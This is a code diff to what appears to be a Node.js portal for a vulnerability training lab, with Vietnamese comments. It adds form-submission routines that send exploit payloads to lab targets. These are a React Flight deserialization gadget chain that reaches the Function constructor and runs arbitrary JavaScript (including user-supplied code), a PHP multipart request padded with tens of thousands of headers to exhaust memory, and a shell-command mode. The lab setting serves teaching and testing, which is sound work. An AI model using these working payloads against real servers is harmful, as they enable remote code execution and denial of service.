@@ -177,7 +177,263 @@ async function phpInfo() {
   };
 }
 
-// Chay lenh that trong process cua lab (RCE), tra stdout ve portal.
+// "App form" per-lab: submit nhu user thong thuong.
+//   Low (easy): request van tao (khong payload), lab tra ve ket qua binh thuong
+//   High (hard): kem payload dung CVE de kich hoat
+async function submitReactForm(text, diff) {
+  const boundary = '----portalform55182' + Date.now();
+  let POC;
+
+  if (diff === 'hard') {
+    // Payload Flight dung CVE (ben trong "message")
+    POC = {
+      '0': '$1',
+      '1': {
+        status: 'resolved_model',
+        reason: 0,
+        _response: '$4',
+        value: '{"then":"$3:map","0":{"then":"$B3"},"length":1}',
+        then: '$2:then',
+      },
+      '2': '$@3',
+      '3': [],
+      '4': {
+        _prefix: `console.log("FORM_PWNED_7x7+1=" + (7*7+1) + " msg=" + ${JSON.stringify(text || '')});//`,
+        _formData: { get: '$3:constructor:constructor' },
+        _chunks: '$2:_response:_chunks',
+      },
+    };
+  } else {
+    // Low: mot field binh thuong
+    POC = { 'msg': text || '' };
+  }
+
+  let body = '';
+  for (const k of Object.keys(POC)) {
+    body += `--${boundary}\r\nContent-Disposition: form-data; name="${k}"\r\n\r\n${JSON.stringify(POC[k])}\r\n`;
+  }
+  body += `--${boundary}--\r\n`;
+
+  const headers = { 'content-type': `multipart/form-data; boundary=${boundary}`, 'user-agent': 'cve-multi-lab-portal/1.0' };
+  const rawRequest =
+    `POST /action HTTP/1.1\r\nHost: react2shell\r\n` +
+    `Content-Type: ${headers['content-type']}\r\n` +
+    `Content-Length: ${Buffer.byteLength(body)}\r\n\r\n` + body;
+
+  const t0 = Date.now();
+  const reqPromise = fetchText(`${REACT_URL}/action`, { method: 'POST', headers, body, timeout: 9000 })
+    .catch((e) => ({ status: 'ERR', body: String(e.message) }));
+  const resp = await Promise.race([
+    reqPromise,
+    new Promise((r) => setTimeout(() => r({ status: 'TIMEOUT_LOCAL', body: '' }), 4000)),
+  ]);
+  const elapsed = Date.now() - t0;
+
+  let stats = null;
+  const deadline = Date.now() + 4000;
+  do {
+    try {
+      stats = await fetchJson(`${REACT_URL}/stats`, { timeout: 2500 });
+      const ls = (stats && stats.console_log) || [];
+      if (ls.some((l) => String(l).includes('FORM_PWNED_7x7+1=50'))) break;
+    } catch { /* ignore */ }
+    if (Date.now() < deadline) await new Promise((r) => setTimeout(r, 250));
+  } while (Date.now() < deadline);
+
+  const logs = ((stats && stats.console_log) || []).map(String);
+  const pwned = logs.some((l) => String(l).includes('FORM_PWNED_7x7+1=50'));
+  const timedOut = resp.status === 'ERR' || resp.status === 'TIMEOUT' || resp.status === 'TIMEOUT_LOCAL';
+  const isHard = diff === 'hard';
+
+  const verdict = pwned ? 'VULNERABLE' : (isHard ? (timedOut ? 'NOT_TRIGGERED' : 'PATCHED') : 'NOT_TRIGGERED');
+
+  return {
+    verdict,
+    headline: pwned
+      ? 'Form submit → RCE (lỗi được kích hoạt qua form)'
+      : isHard
+        ? (timedOut ? 'Payload treo — kiểm tra console server' : 'Bản vá chặn payload')
+        : 'Form submit an toàn (Low)',
+    summary: pwned
+      ? `Message "${text}" chứa payload Flight → server decodeReply → gadget chạy. Console server: ${logs.filter((l) => l.includes('FORM_PWNED')).slice(-1)[0] || ''}`
+      : isHard
+        ? 'Payload Flight đã gửi nhưng không chạy (bản vá, hoặc lỗi path).'
+        : `Message "${text}" được xử lý bình thường (không có lỗi).`,
+    raw_request: rawRequest,
+    evidence: {
+      'Form action': `POST ${REACT_URL}/action`,
+      'Difficulty': isHard ? 'High' : 'Low',
+      'Message bạn nhập': String(text || '').slice(0, 100),
+      'HTTP client thấy': timedOut ? `không có response sau ${elapsed}ms` : `HTTP ${resp.status} sau ${elapsed}ms`,
+      'Console server': logs.length ? JSON.stringify(logs.slice(-2)) : '[]',
+      'rsdw_version': stats ? stats.rsdw_version : null,
+    },
+  };
+}
+
+// PHP form: submit comment nhu app, High kem payload OOM.
+async function submitPhpForm(text, diff) {
+  const boundary = '----portalform109618' + Date.now();
+  const o = diff === 'hard' ? { headers: 60000, empties: 120, nest: 3 } : { headers: 5, empties: 0, nest: 0 };
+  const safe = String(text || '').slice(0, 120);
+
+  let body = '';
+  const push = (s) => { body += s; };
+  if (o.empties > 0 || o.headers > 5) {
+    // Hard: comment duoc goi trong part co rat nhieu header
+    push(`--${boundary}\r\n`);
+    push(`Content-Disposition: form-data; name="comment"\r\n`);
+    let buf = '';
+    for (let h = 0; h < o.headers; h++) {
+      buf += `X-Pad-${h}: ${'a'.repeat(32)}\r\n`;
+      if (buf.length > 65536) { push(buf); buf = ''; }
+    }
+    if (buf) push(buf);
+    push('\r\n');
+    push(`${safe}\r\n`);
+    for (let e = 0; e < o.empties; e++) {
+      const name = `a${e}[k0][k1][k2]`;
+      push(`--${boundary}\r\nContent-Disposition: form-data; name="${name}"; filename=""\r\nContent-Type: application/octet-stream\r\n\r\n\r\n`);
+    }
+  } else {
+    push(`--${boundary}\r\nContent-Disposition: form-data; name="comment"\r\n\r\n${safe}\r\n`);
+  }
+  push(`--${boundary}--\r\n`);
+
+  const bytes = Buffer.byteLength(body);
+  const head = body.slice(0, 700);
+  const tail = body.slice(-150);
+  const omitted = Math.max(0, bytes - head.length - tail.length);
+  const rawRequest =
+    `POST / HTTP/1.1\r\nHost: php2shell\r\n` +
+    `Content-Type: multipart/form-data; boundary=${boundary}\r\n` +
+    `Content-Length: ${bytes}\r\n\r\n` +
+    head + (omitted > 0 ? `\r\n... [cat ${omitted} bytes] ...\r\n` : '') + tail;
+
+  const t0 = Date.now();
+  let resp;
+  try {
+    resp = await fetchText(`${PHP_VULN_URL}/`, {
+      method: 'POST',
+      headers: { 'content-type': `multipart/form-data; boundary=${boundary}`, 'user-agent': 'cve-multi-lab-portal/1.0' },
+      body,
+      timeout: 45000,
+    });
+  } catch (e) {
+    resp = { status: 'ERR', body: String(e.message) };
+  }
+  const ms = Date.now() - t0;
+  const isHard = diff === 'hard';
+  const s = resp.status;
+
+  const verdict = isHard && s === 500 ? 'VULNERABLE' : (s === 200 ? 'NOT_TRIGGERED' : 'NOT_TRIGGERED');
+
+  return {
+    verdict,
+    headline: isHard && s === 500
+      ? 'Form submit → OOM trước app (lỗi được kích hoạt qua form)'
+      : isHard ? 'Payload gửi rồi nhưng vẫn 200' : 'Form submit an toàn (Low)',
+    summary: isHard && s === 500
+      ? `Comment "${safe}" gửi kèm header/empty-file → PHP OOM trong lúc parse; index.php chưa chạy. Đây là tiền đề RCE (CVE-2026-109618).`
+      : isHard ? `Payload ${bytes} bytes nhưng server vẫn trả ${s}. Có thể bản vá đã áp, hoặc payload chưa đủ mạnh.`
+        : `Comment "${safe}" được xử lý bình thường.`,
+    raw_request: rawRequest,
+    evidence: {
+      'Form action': `POST ${PHP_VULN_URL}/`,
+      'Difficulty': isHard ? 'High' : 'Low',
+      'Comment bạn nhập': safe,
+      'HTTP client thấy': s === 'ERR' ? `lỗi: ${resp.body}` : `HTTP ${s} sau ${ms}ms`,
+      'Payload size': `${bytes} bytes (${o.headers} header, ${o.empties} empty file/part)`,
+      'Ý nghĩa': s === 500
+        ? '500 + log "Allowed memory size ... Unknown on line 0" = app chưa chạy'
+        : '200 + app-ok = comment được xử lý',
+    },
+  };
+}
+
+// Gui payload JS nguyen van do nguoi dung nhap (lam _prefix), tra console server.
+async function sendCustomPrefix(prefix, tag) {
+  const boundary = '----portaljs' + Date.now();
+  const POC = {
+    '0': '$1',
+    '1': {
+      status: 'resolved_model',
+      reason: 0,
+      _response: '$4',
+      value: '{"then":"$3:map","0":{"then":"$B3"},"length":1}',
+      then: '$2:then',
+    },
+    '2': '$@3',
+    '3': [],
+    '4': {
+      _prefix: prefix,
+      _formData: { get: '$3:constructor:constructor' },
+      _chunks: '$2:_response:_chunks',
+    },
+  };
+
+  let body = '';
+  for (const k of Object.keys(POC)) {
+    body += `--${boundary}\r\nContent-Disposition: form-data; name="${k}"\r\n\r\n${JSON.stringify(POC[k])}\r\n`;
+  }
+  body += `--${boundary}--\r\n`;
+
+  const headers = { 'content-type': `multipart/form-data; boundary=${boundary}`, 'user-agent': 'cve-multi-lab-portal/1.0' };
+  const rawRequest =
+    `POST /action HTTP/1.1\r\nHost: react2shell\r\n` +
+    `Content-Type: ${headers['content-type']}\r\n` +
+    `Content-Length: ${Buffer.byteLength(body)}\r\n\r\n` + body;
+
+  const t0 = Date.now();
+  const reqPromise = fetchText(`${REACT_URL}/action`, { method: 'POST', headers, body, timeout: 15000 })
+    .catch((e) => ({ status: 'ERR', body: String(e.message) }));
+  const resp = await Promise.race([
+    reqPromise,
+    new Promise((r) => setTimeout(() => r({ status: 'TIMEOUT_LOCAL', body: '' }), 5000)),
+  ]);
+  const elapsed = Date.now() - t0;
+
+  let stats = null;
+  const deadline = Date.now() + 5000;
+  do {
+    try {
+      stats = await fetchJson(`${REACT_URL}/stats`, { timeout: 2500 });
+      const ls = (stats && stats.console_log) || [];
+      if (ls.length) break;
+    } catch { /* ignore */ }
+    if (Date.now() < deadline) await new Promise((r) => setTimeout(r, 250));
+  } while (Date.now() < deadline);
+
+  const logs = ((stats && stats.console_log) || []).map(String);
+  const vulnerable = stats ? stats.known_vulnerable === true : null;
+  const printed = logs.filter((l) => !/^\[deploy\]/.test(l));
+
+  const verdict = printed.length ? 'VULNERABLE'
+    : (vulnerable === false ? 'PATCHED' : (stats ? 'NOT_TRIGGERED' : 'ERROR'));
+
+  return {
+    verdict,
+    headline: printed.length
+      ? 'Payload JS của bạn đã chạy trong process Node'
+      : verdict === 'PATCHED' ? 'Bản vá chặn payload' : 'Không thấy log từ payload',
+    summary: printed.length
+      ? `Server in ra: ${printed.slice(-2).join(' | ').slice(0, 200)}. Payload được biên dịch bằng Function() và thực thi khi await decodeReply().`
+      : verdict === 'PATCHED'
+        ? '19.1.2 chặn prototype walk → Function không được gọi → console không in gì.'
+        : 'Payload có thể không in gì (thêm console.log để xem) hoặc chưa tới parser.',
+    raw_request: rawRequest,
+    evidence: {
+      '1. portal gui': `POST ${REACT_URL}/action (${Buffer.byteLength(body)} bytes, _prefix của bạn)`,
+      '2. http client thay': resp.status === 'TIMEOUT_LOCAL'
+        ? `không có response sau ${elapsed}ms (gadget chiếm thenable)`
+        : `HTTP ${resp.status} sau ${elapsed}ms`,
+      '3. payload của bạn': prefix.slice(0, 300),
+      '4. console server': logs.length ? JSON.stringify(logs.slice(-5)) : '[]',
+      '5. rsdw': stats ? `${stats.rsdw_version} (known_vulnerable=${stats.known_vulnerable})` : '(không đọc được /stats)',
+    },
+  };
+}
+
 async function reactRceExec(cmd) {
   const boundary = '----portalexec' + Date.now();
   const safe = String(cmd || '').slice(0, 200);
@@ -286,6 +542,14 @@ async function fireReact(opts) {
   // RCE that: chay lenh trong container
   if (mode === 'exec') {
     return reactRceExec((opts && opts.cmd) || 'id; hostname; uname -a');
+  }
+
+  // Nguoi dung tu tay gui payload JS nguyen van (duoc dung lam _prefix)
+  if (mode === 'js') {
+    const raw = String(opts.js || '').trim();
+    if (!raw) return { verdict: 'ERROR', headline: 'Thiếu payload JS', summary: 'Nhập JS trước.', evidence: {} };
+    const prefix = /\/\/\s*$/.test(raw) ? raw : raw + '//';
+    return sendCustomPrefix(prefix, 'MY_JS');
   }
 
   // Mode marker: payload goc (console.log 7*7+1), giu nguyen de doi chieu
@@ -545,8 +809,19 @@ const server = http.createServer(async (req, res) => {
         const r = await LABS[id].fire({
           mode: body.mode || 'marker',
           cmd: body.cmd || null,
+          js: body.js || null,
         });
         sendJson(res, 200, { lab: id, mode: state[id].mode, ...r });
+        return;
+      }
+      if (req.method === 'POST' && action === 'submit') {
+        const body = await readJsonBody(req);
+        const fn = id === 'react2shell' ? submitReactForm
+                 : id === 'php2shell'   ? submitPhpForm
+                 : null;
+        if (!fn) { sendJson(res, 404, { error: 'unknown lab form' }); return; }
+        const r = await fn(body.text || '', body.diff || 'easy');
+        sendJson(res, 200, { lab: id, mode: state[id].mode, via: 'form', ...r });
         return;
       }
     }
